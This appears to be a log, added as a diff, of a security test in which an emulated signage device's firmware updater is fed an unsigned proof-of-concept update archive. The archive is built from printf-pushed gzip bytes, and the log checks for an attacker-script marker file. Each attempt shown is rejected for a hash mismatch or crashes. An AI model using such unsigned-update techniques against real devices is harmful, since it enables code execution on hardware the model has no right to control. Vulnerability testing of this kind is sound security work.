+7dbe0a56001ededd7d5813ea0b8dd8f2c76495673bfd93e5536a1d7a81397db2  /var/tmp/case/impala-8.2.76-update.bsfw
+--- $ check-for-update --scan /var/tmp/case
+BOOTLOADER ENVIRONMENT CORRUPT. PLEASE RUN MANUFACTURING TEST
+SRB not valid. Please run manufacturing test.
+LHS=512 (0x200)
+RHS=2048 (0x800)
+[  260.355568] User space assert from process 367: nand->GetWriteSize()==BLOCK_SIZE
+[  260.355568] ASSERT Executing lib/hardware/bs_device_data.cpp:75:BrightSignDeviceData::BrightSignDeviceData(const Pointer&)
+Aborted
+scan_rc=134
+--- /tmp/b07_13_pwned:
+(absent: attacker applyfw.sh NOT executed)
+--- /var/run/apply-firmware-update.sh:
+(absent)
+--- files left in scan dir:
+drwxr-xr-x    2 root     root            60 Dec 28 09:03 .
+drwxr-xr-x    7 root     root           220 Dec 28 09:03 ..
+-rw-r--r--    1 root     root           908 Dec 28 09:03 impala-8.2.76-update.bsfw
+=== END A
+
+### STEP '' rc=0 (0.25s)
+$ echo 4 > /proc/sys/kernel/printk; rmmod nandsim; ls -l /dev/mtd0 2>&1 | tail -1
+# echo 4 > /proc/sys/kernel/printk; rmmod nandsim; ls -l /dev/mtd0 2>&1 | tail -
+1
+ls: /dev/mtd0: No such file or directory
+
+### STEP '' rc=-1 (0.0s)
+$ insmod /var/tmp/kmod/nandsim.ko id_bytes=0x98,0xda,0x90,0x15,0x76; echo insmod_rc=$?; cat /var/tmp/rp/mtd; cat /sys/class/mtd/mtd0/writesize /sys/class/mtd/mtd0/oobsize /sys/class/mtd/mtd0/erasesize /sys/class/mtd/mtd0/size 2>&1
+HOST-ERROR ValueError: Serial command line exceeds 180 bytes: 228
+
+### STEP '' rc=0 (0.13s)
+$ insmod /var/tmp/kmod/nandsim.ko id_bytes=0x98,0xda,0x90,0x15,0x76; echo insmod_rc=$?
+# insmod /var/tmp/kmod/nandsim.ko id_bytes=0x98,0xda,0x90,0x15,0x76; echo insmod
+_rc=$?
+insmod_rc=0
+
+### STEP '' rc=0 (0.12s)
+$ cat /var/tmp/rp/mtd
+# cat /var/tmp/rp/mtd
+dev:    size   erasesize  name
+mtd0: 10000000 00020000 "NAND simulator partition 0"
+
+### STEP '' rc=0 (0.04s)
+$ cd /sys/class/mtd/mtd0; cat name writesize oobsize erasesize size
+# cd /sys/class/mtd/mtd0; cat name writesize oobsize erasesize size
+NAND simulator partition 0
+2048
+64
+131072
+268435456
+
+### STEP '' rc=0 (4.6s)
+$ sh /var/tmp/guest_emu.sh A 0 unsigned-poc.bsfw
+# sh /var/tmp/guest_emu.sh A 0 unsigned-poc.bsfw
+99__=$?
+=== CASE A: Secure-keys=0 archive=unsigned-poc.bsfw
+--- emulated /proc/boardid:
+Family: impala
+ID: QEMUEMUL001
+BOLT-version: 7.0.16
+Bootloader-version: 8.2.75
+Secure-boot: 0
+Secure-keys: 0
+--- /proc/mtd:
+dev:    size   erasesize  name
+mtd0: 10000000 00020000 "flash0.devid"
+--- /dev/mtd0:
+crw-------    1 root     root       90,   0 Dec 28 09:05 /dev/mtd0
+--- update file:
+-rw-r--r--    1 root     root           908 Dec 28 09:06 impala-8.2.76-update.bsfw
+7dbe0a56001ededd7d5813ea0b8dd8f2c76495673bfd93e5536a1d7a81397db2  /var/tmp/case/impala-8.2.76-update.bsfw
+--- $ check-for-update --scan /var/tmp/case
+BOOTLOADER ENVIRONMENT CORRUPT. PLEASE RUN MANUFACTURING TEST
+SRB not valid. Please run manufacturing test.
+Minimum firmware version not found in device tree!
+Firmware calculated hash: 183b028ca016b8de076dad1a9c2261437cf10d94776f95c4bf2904fb2a79ce57
+Firmware expected hash: 32e04347a76f69e85f217aece13c9b855f1e918019fcc381d6c55e746fa1d4e4
+
+Upgrade malformed: Firmware hash mismatch (renaming)
+scan_rc=3
+--- /tmp/b07_13_pwned:
+(absent: attacker applyfw.sh NOT executed)
+--- /var/run/apply-firmware-update.sh:
+(absent)
+--- files left in scan dir:
+drwxr-xr-x    2 root     root            60 Dec 28 09:06 .
+drwxr-xr-x    7 root     root           220 Dec 28 09:06 ..
+-rw-r--r--    1 root     root           908 Dec 28 09:06 impala-8.2.76-update.bsfw_corrupt
+=== END A
+
+### STEP '' rc=0 (0.02s)
+$ : > /var/tmp/push.gz
+# : > /var/tmp/push.gz
+
+### STEP '' rc=0 (0.05s)
+$ printf '\037\213\010\000\000\000\000\000\002\377\225\221\311\116\043\061\020\206\357\176\212\042\160\040\243\351\305\275' >> /var/tmp/push.gz
+# printf '\037\213\010\000\000\000\000\000\002\377\225\221\311\116\043\061\020\2
+06\357\176\212\042\160\040\243\351\305\275' >> /var/tmp/push.gz
+
+### STEP '' rc=0 (0.05s)
+$ printf '\007\015\034\230\115\134\020\022\032\241\071\205\152\057\261\105\307\156\331\356\100\336\176\272\041\320\034\063' >> /var/tmp/push.gz
+# printf '\007\015\034\230\115\134\020\022\032\241\071\205\152\057\261\105\307\1
+56\331\356\100\336\176\272\041\320\034\063' >> /var/tmp/push.gz
+
+### STEP '' rc=0 (0.05s)
+$ printf '\226\345\255\124\137\375\177\371\344\033\072\246\256\010\366\175\267\227\317\261\127\011\114\043\205\171\244\237' >> /var/tmp/push.gz
+# printf '\226\345\255\124\137\375\177\371\344\033\072\246\256\010\366\175\267\2
+27\317\261\127\011\114\043\205\171\244\237' >> /var/tmp/push.gz
+
+### STEP '' rc=0 (0.05s)
+$ printf '\326\252\050\136\367\234\226\207\350\043\071\075\111\132\155\022\257\310\051\134\247\165\104\163\270\263\337\057' >> /var/tmp/push.gz
+# printf '\326\252\050\136\367\234\226\207\350\043\071\075\111\132\155\022\257\3
+10\051\134\247\165\104\163\270\263\337\057' >> /var/tmp/push.gz
+
+### STEP '' rc=0 (0.06s)
+$ printf '\000\103\100\366\044\134\304\254\011\316\166\235\340\060\327\371\012\342\105\260\041\114\217\036\234\265\001\332' >> /var/tmp/push.gz
+# printf '\000\103\100\366\044\134\304\254\011\316\166\235\340\060\327\371\012\3
+42\105\260\041\114\217\036\234\265\001\332' >> /var/tmp/push.gz
+
+### STEP '' rc=0 (0.06s)
+$ printf '\075\060\045\330\123\044\255\213\206\236\143\020\040\235\335\002\232\021\075\011\325\073\001\101\141\000\206\316' >> /var/tmp/push.gz
+# printf '\075\060\045\330\123\044\255\213\206\236\143\020\040\235\335\002\232\0
+21\075\011\325\073\001\101\141\000\206\316' >> /var/tmp/push.gz
+
+### STEP '' rc=0 (0.06s)
+$ printf '\151\341\301\130\360\172\143\060\014\116\304\160\023\300\232\156\017\116\060\353\270\207\176\304\112\030\347\133' >> /var/tmp/push.gz
+# printf '\151\341\301\130\360\172\143\060\014\116\304\160\023\300\232\156\017\1
+16\060\353\270\207\176\304\112\030\347\133' >> /var/tmp/push.gz
+
+### STEP '' rc=0 (0.06s)
+$ printf '\051\155\115\114\004\123\026\026\167\017\267\077\177\104\327\177\243\077\267\367\067\277\137\317\367\277\036\140' >> /var/tmp/push.gz
+# printf '\051\155\115\114\004\123\026\026\167\017\267\077\177\104\327\177\243\0
+77\267\367\067\277\137\317\367\277\036\140' >> /var/tmp/push.gz
+
+### STEP '' rc=0 (0.05s)
+$ printf '\320\374\362\354\134\163\210\206\045\014\136\270\367\233\131\216\365\067\273\313\263\057\013\270\202\044\154\373' >> /var/tmp/push.gz
+# printf '\320\374\362\354\134\163\210\206\045\014\136\270\367\233\131\216\365\0
+67\273\313\263\057\013\270\202\044\154\373' >> /var/tmp/push.gz
+
+### STEP '' rc=0 (0.05s)
+$ printf '\244\115\353\065\315\327\375\263\021\374\100\235\335\301\371\273\173\350\161\337\131\344\113\160\203\061\332\154' >> /var/tmp/push.gz
+# printf '\244\115\353\065\315\327\375\263\021\374\100\235\335\301\371\273\173\3
+50\161\337\131\344\113\160\203\061\332\154' >> /var/tmp/push.gz
+
+### STEP '' rc=0 (0.05s)
+$ printf '\106\273\027\060\141\227\013\102\264\221\166\075\332\335\142\110\216\351\173\366\021\175\044\364\055\173\213\143' >> /var/tmp/push.gz
+# printf '\106\273\027\060\141\227\013\102\264\221\166\075\332\335\142\110\216\3
+51\173\366\021\175\044\364\055\173\213\143' >> /var/tmp/push.gz
+
+### STEP '' rc=0 (0.05s)
+$ printf '\137\214\110\216\310\256\077\145\353\155\217\035\036\024\354\204\341\326\035\245\200\322\231\321\072\275\121\141' >> /var/tmp/push.gz
+# printf '\137\214\110\216\310\256\077\145\353\155\217\035\036\024\354\204\341\3
+26\035\245\200\322\231\321\072\275\121\141' >> /var/tmp/push.gz
+
+### STEP '' rc=0 (0.05s)
+$ printf '\372\200\017\216\363\143\227\377\127\113\023\147\161\135\021\242\320\253\265\127\230\225\325\121\132\252\162\146' >> /var/tmp/push.gz
+# printf '\372\200\017\216\363\143\227\377\127\113\023\147\161\135\021\242\320\2
+53\265\127\230\225\325\121\132\252\162\146' >> /var/tmp/push.gz
+
+### STEP '' rc=0 (0.05s)
+$ printf '\210\272\155\127\025\107\136\026\015\315\051\055\045\105\336\310\262\250\122\314\062\301\261\246\345\152\045\130' >> /var/tmp/push.gz
+# printf '\210\272\155\127\025\107\136\026\015\315\051\055\045\105\336\310\262\2
+50\122\314\062\301\261\246\345\152\045\130' >> /var/tmp/push.gz
+
+### STEP '' rc=0 (0.05s)
+$ printf '\121\061\231\323\272\154\012\051\053\132\212\272\141\110\363\264\041\344\037\034\305\073\276\014\003\000\000' >> /var/tmp/push.gz
+# printf '\121\061\231\323\272\154\012\051\053\132\212\272\141\110\363\264\041\3
+44\037\034\305\073\276\014\003\000\000' >> /var/tmp/push.gz
+
+### STEP '' rc=0 (0.05s)
+$ gunzip -c /var/tmp/push.gz > /var/tmp/poc/unsigned-v2.bsfw; echo push_rc=$?; wc -c /var/tmp/poc/unsigned-v2.bsfw
+# gunzip -c /var/tmp/push.gz > /var/tmp/poc/unsigned-v2.bsfw; echo push_rc=$?; w
+c -c /var/tmp/poc/unsigned-v2.bsfw
+0_116__=$?
+push_rc=0
+780 /var/tmp/poc/unsigned-v2.bsfw
+
+### STEP '' rc=0 (4.64s)
+$ sh /var/tmp/guest_emu.sh B 0 unsigned-v2.bsfw
+# sh /var/tmp/guest_emu.sh B 0 unsigned-v2.bsfw
+17__=$?
+=== CASE B: Secure-keys=0 archive=unsigned-v2.bsfw
+--- emulated /proc/boardid:
+Family: impala
+ID: QEMUEMUL001
+BOLT-version: 7.0.16
+Bootloader-version: 8.2.75
+Secure-boot: 0
+Secure-keys: 0
+--- /proc/mtd:
+dev:    size   erasesize  name
+mtd0: 10000000 00020000 "flash0.devid"
+--- /dev/mtd0:
+crw-------    1 root     root       90,   0 Dec 28 09:05 /dev/mtd0
+--- update file:
+-rw-r--r--    1 root     root           780 Dec 28 09:11 impala-8.2.76-update.bsfw
+e41e91865ae19ac16686982bbe780ef225e6cb6af5a625f4f95b8447c1d3752c  /var/tmp/case/impala-8.2.76-update.bsfw
+--- $ check-for-update --scan /var/tmp/case
+BOOTLOADER ENVIRONMENT CORRUPT. PLEASE RUN MANUFACTURING TEST
+SRB not valid. Please run manufacturing test.
+Minimum firmware version not found in device tree!
+Firmware calculated hash: f9724b3a78a6c4edd7355b5e819ebb04a60145044f4ab032232fdd2ce08954f0
+Firmware expected hash: 
+
+Upgrade malformed: Firmware hash mismatch (renaming)
+scan_rc=3
+--- /tmp/b07_13_pwned:
+(absent: attacker applyfw.sh NOT executed)
+--- /var/run/apply-firmware-update.sh:
+(absent)
+--- files left in scan dir:
+drwxr-xr-x    2 root     root            60 Dec 28 09:11 .
+drwxr-xr-x    7 root     root           220 Dec 28 09:11 ..
+-rw-r--r--    1 root     root           780 Dec 28 09:11 impala-8.2.76-update.bsfw_corrupt
+=== END B
+
